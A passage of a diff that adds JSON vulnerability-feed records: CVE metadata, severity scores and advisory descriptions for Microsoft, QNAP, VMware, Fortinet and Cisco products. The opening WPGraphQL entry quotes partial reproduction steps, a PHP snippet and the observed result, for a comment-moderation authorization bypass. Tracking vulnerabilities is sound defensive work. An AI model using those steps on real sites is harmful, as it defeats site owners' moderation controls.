array_keys(array_filter((array)$user->allcaps)),\n    \"status\" => $result[\"data\"][\"updateComment\"][\"comment\"][\"status\"] ?? null,\n    \"db_comment_approved\" => get_comment($comment_id)->comment_approved ?? null,\n    \"comment_id\" => $comment_id\n  ]);\n  '\n```\n\n3. Observe result:\n\n- role_caps is empty (or no moderate_comments)\n- mutation returns status: APPROVE\n- DB value becomes comment_approved = 1\n\n### Impact\n\nThis is an authorization bypass / broken access control issue in comment moderation state transitions. Any deployment using WPGraphQL comment mutations where low-privileged users can make comments is impacted. Moderation policy can be bypassed by self-approving content.",
+        "description_llm": "WPGraphQL provides a GraphQL API for WordPress sites. Prior to version 2.10.0, an authorization flaw in updateComment allows an authenticated low-privileged user (including a custom role with zero capabilities) to change moderation status of their own comment without the moderate_comments capability.",
+        "id": "CVE-2026-33290",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T15:53:48.067000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://github.com/wp-graphql/wp-graphql/releases/tag/wp-graphql%2Fv2.10.0",
+          "https://github.com/wp-graphql/wp-graphql/security/advisories/GHSA-9hc3-mh5h-4fgh"
+        ],
+        "published": "2026-03-24T01:17:01.677000+00:00",
+        "references_count": 2,
+        "score": {
+          "base": 4.3
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:23.937000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20959"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office SharePoint"
+          }
+        ],
+        "description": "Improper neutralization of input during web page generation ('cross-site scripting') in Microsoft Office SharePoint allows an authorized attacker to perform spoofing over a network.",
+        "description_llm": "Improper neutralization of input during web page generation ('cross-site scripting') in Microsoft Office SharePoint allows an authorized attacker to perform spoofing over a network.",
+        "id": "CVE-2026-20959",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:19:39.877000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:23.937000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 4.6
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:24.260000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20963"
+        },
+        {
+          "tags": [
+            "US Government Resource"
+          ],
+          "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-20963"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office SharePoint"
+          }
+        ],
+        "description": "Deserialization of untrusted data in Microsoft Office SharePoint allows an authorized attacker to execute code over a network.",
+        "description_llm": "Deserialization of untrusted data in Microsoft Office SharePoint allows an authorized attacker to execute code over a network.",
+        "id": "CVE-2026-20963",
+        "known_exploited": true,
+        "last_modified": "2026-03-19T13:09:24.293000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-20963"
+        ],
+        "published": "2026-01-13T18:16:24.260000+00:00",
+        "references_count": 2,
+        "score": {
+          "base": 8.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:23.790000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20958"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office SharePoint"
+          }
+        ],
+        "description": "Server-side request forgery (ssrf) in Microsoft Office SharePoint allows an authorized attacker to disclose information over a network.",
+        "description_llm": "Server-side request forgery (ssrf) in Microsoft Office SharePoint allows an authorized attacker to disclose information over a network.",
+        "id": "CVE-2026-20958",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:21:51.797000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:23.790000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.4
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:22.007000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20946"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-20946",
+        "known_exploited": false,
+        "last_modified": "2026-01-16T16:16:28.527000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:22.007000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:23.307000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20955"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Untrusted pointer dereference in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Untrusted pointer dereference in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-20955",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:49:54.657000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:23.307000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:23.467000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20956"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Untrusted pointer dereference in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Untrusted pointer dereference in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-20956",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:48:42.527000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:23.467000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:22.653000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20950"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Use after free in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Use after free in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-20950",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:50:35.867000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:22.653000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T18:16:23.627000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-20957"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0010",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Integer underflow (wrap or wraparound) in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "An integer underflow vulnerability in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-20957",
+        "known_exploited": false,
+        "last_modified": "2026-01-14T19:47:43.980000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T18:16:23.627000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:42.393000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26131"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0085",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0085",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": ".NET"
+          }
+        ],
+        "description": "Incorrect default permissions in .NET allows an authorized attacker to elevate privileges locally.",
+        "description_llm": "Incorrect default permissions in .NET allows an authorized attacker to elevate privileges locally.",
+        "id": "CVE-2026-26131",
+        "known_exploited": false,
+        "last_modified": "2026-03-11T13:53:20.707000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:42.393000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:42.223000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26130"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0085",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0085",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "ASP.NET Core"
+          }
+        ],
+        "description": "Allocation of resources without limits or throttling in ASP.NET Core allows an unauthorized attacker to deny service over a network.",
+        "description_llm": "Allocation of resources without limits or throttling in ASP.NET Core allows an unauthorized attacker to deny service over a network.",
+        "id": "CVE-2026-26130",
+        "known_exploited": false,
+        "last_modified": "2026-03-11T13:53:20.707000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:42.223000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.5
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:38.820000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26107"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Use after free in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Use after free in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-26107",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T16:01:56.920000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:38.820000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:39.030000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26108"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Heap-based buffer overflow in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Heap-based buffer overflow in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-26108",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T17:01:37.080000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:39.030000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:39.270000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26109"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "description_llm": "Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to execute code locally.",
+        "id": "CVE-2026-26109",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T16:04:59.440000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:39.270000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.4
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:43.110000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26144"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0084",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Office Excel"
+          }
+        ],
+        "description": "Improper neutralization of input during web page generation ('cross-site scripting') in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.",
+        "description_llm": "Improper neutralization of input during web page generation ('cross-site scripting') in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.",
+        "id": "CVE-2026-26144",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T17:02:42.510000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:43.110000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.5
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:41.180000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-26118"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0082",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0082",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "description": "Server-side request forgery (ssrf) in Azure MCP Server allows an authorized attacker to elevate privileges over a network.",
+        "description_llm": "Server-side request forgery (ssrf) in Azure MCP Server allows an authorized attacker to elevate privileges over a network.",
+        "id": "CVE-2026-26118",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T20:12:47.740000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:41.180000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:27.180000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-24297"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0080",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0080",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Windows Kerberos"
+          }
+        ],
+        "description": "Concurrent execution using shared resource with improper synchronization ('race condition') in Windows Kerberos allows an unauthorized attacker to bypass a security feature over a network.",
+        "description_llm": "A race condition in Windows Kerberos allows an unauthorized attacker to bypass a security feature over a network.",
+        "id": "CVE-2026-24297",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T18:48:18.110000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:27.180000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:33.123000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-25177"
+        }
+      ],
+      "source": {
+        "discovery_url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0080",
+        "type": "org_rss",
+        "url": "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0080",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Active Directory Domain Services"
+          }
+        ],
+        "description": "Improper restriction of names for files and other resources in Active Directory Domain Services allows an authorized attacker to elevate privileges over a network.",
+        "description_llm": "Improper restriction of names for files and other resources in Active Directory Domain Services allows an authorized attacker to elevate privileges over a network.",
+        "id": "CVE-2026-25177",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T18:07:58.767000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:33.123000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2025-12-16T03:15:58.200000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://www.qnap.com/en/security-advisory/qsa-25-45"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-216/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-216/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "qnap"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "QTS",
+            "version": "5.2.7.3297 build 20251024"
+          },
+          {
+            "product": "QuTS hero h5",
+            "version": "2.7.3297 build 20251024"
+          },
+          {
+            "product": "QuTS hero h5",
+            "version": "3.1.3292 build 20251024"
+          }
+        ],
+        "description": "An improper neutralization of argument delimiters in a command vulnerability has been reported to affect several QNAP operating system versions. The remote attackers can then exploit the vulnerability to alter execution logic.\n\nWe have already fixed the vulnerability in the following versions:\nQTS 5.2.7.3297 build 20251024 and later\nQuTS hero h5.2.7.3297 build 20251024 and later\nQuTS hero h5.3.1.3292 build 20251024 and later",
+        "description_llm": "An improper neutralization of argument delimiters in a command vulnerability has been reported to affect several QNAP operating system versions.",
+        "id": "CVE-2025-62847",
+        "known_exploited": false,
+        "last_modified": "2025-12-17T13:56:48.937000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2025-12-16T03:15:58.200000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.5
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2025-07-15T19:15:22.413000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://support.broadcom.com/web/ecx/support-content-notification/-/external/content/SecurityAdvisories/0/35877"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-190/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-190/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "VMware"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "ESXi"
+          },
+          {
+            "product": "Workstation"
+          },
+          {
+            "product": "Fusion"
+          }
+        ],
+        "description": "VMware ESXi, Workstation, and Fusion contain a heap-overflow vulnerability in the PVSCSI (Paravirtualized SCSI) controller that leads to an out of-bounds write.\u00a0A malicious actor with local administrative privileges on a virtual machine may exploit this issue to execute code as the virtual machine's VMX process running on the host. On ESXi, the exploitation is contained within the VMX sandbox and exploitable only with configurations that are unsupported. On Workstation and Fusion, this may lead to code execution on the machine where Workstation or Fusion is installed.",
+        "description_llm": "VMware ESXi, Workstation, and Fusion contain a heap-overflow vulnerability in the PVSCSI (Paravirtualized SCSI) controller that leads to an out of-bounds write.",
+        "id": "CVE-2025-41238",
+        "known_exploited": false,
+        "last_modified": "2025-07-15T20:07:28.023000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2025-07-15T19:15:22.413000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 9.3
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:19.110000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-24289"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-184/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-184/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Windows Kernel"
+          }
+        ],
+        "description": "Use after free in Windows Kernel allows an authorized attacker to elevate privileges locally.",
+        "description_llm": "A use-after-free vulnerability exists in the Windows Kernel, allowing a local attacker to elevate privileges.",
+        "id": "CVE-2026-24289",
+        "known_exploited": false,
+        "last_modified": "2026-03-13T19:15:45.500000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:19.110000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.8
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-10T18:18:15.073000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-23668"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-180/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-180/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Microsoft"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Microsoft Graphics Component"
+          }
+        ],
+        "description": "Concurrent execution using shared resource with improper synchronization ('race condition') in Microsoft Graphics Component allows an authorized attacker to elevate privileges locally.",
+        "description_llm": "A race condition in the Microsoft Graphics Component allows an authorized attacker to elevate privileges locally.",
+        "id": "CVE-2026-23668",
+        "known_exploited": false,
+        "last_modified": "2026-03-12T20:23:17.597000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-10T18:18:15.073000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.0
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-02-10T16:16:09.260000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://fortiguard.fortinet.com/psirt/FG-IR-25-661"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-115/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-115/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Fortinet"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "FortiClientWindows",
+            "version": "7.4.0 through 7.4.4"
+          },
+          {
+            "product": "FortiClientWindows",
+            "version": "7.2.0 through 7.2.12"
+          },
+          {
+            "product": "FortiClientWindows",
+            "version": "7.0 all versions"
+          }
+        ],
+        "description": "An Improper Link Resolution Before File Access ('Link Following') vulnerability [CWE-59] vulnerability in Fortinet FortiClientWindows 7.4.0 through 7.4.4, FortiClientWindows 7.2.0 through 7.2.12, FortiClientWindows 7.0 all versions may allow a local low-privilege attacker to perform an arbitrary file write with elevated permissions via crafted named pipe messages.",
+        "description_llm": "An Improper Link Resolution Before File Access ('Link Following') vulnerability in Fortinet FortiClientWindows may allow a local low-privilege attacker to perform an arbitrary file write with elevated permissions.",
+        "id": "CVE-2025-62676",
+        "known_exploited": false,
+        "last_modified": "2026-02-12T16:06:17.343000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-02-10T16:16:09.260000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.1
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-07T17:16:02.877000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-snort3-dcerpc-vulns-J9HNF4tH"
+        }
+      ],
+      "source": {
+        "discovery_url": "http://www.zerodayinitiative.com/advisories/ZDI-26-045/",
+        "type": "org_rss",
+        "url": "http://www.zerodayinitiative.com/advisories/ZDI-26-045/",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Snort 3 Detection Engine"
+          }
+        ],
+        "description": "Multiple Cisco products are affected by a vulnerability in the processing of DCE/RPC requests that could allow an unauthenticated, remote attacker to cause the Snort 3 Detection Engine to leak sensitive information or to restart, resulting in an interruption of packet inspection.\r\n\r\nThis vulnerability is due to an error in buffer handling logic when processing DCE/RPC requests, which can result in a buffer out-of-bounds read. An attacker could exploit this vulnerability by sending a large number of DCE/RPC requests through an established connection that is inspected by Snort 3. A successful exploit could allow the attacker to obtain sensitive information in the Snort 3 data stream.",
+        "description_llm": "A vulnerability in Cisco products allows an unauthenticated, remote attacker to cause the Snort 3 Detection Engine to leak sensitive information or restart.",
+        "id": "CVE-2026-20027",
+        "known_exploited": false,
+        "last_modified": "2026-01-08T18:08:54.147000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-07T17:16:02.877000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.3
+        },
+        "severity": "MEDIUM"
+      }
+    }
+  ],
+  "sources": {
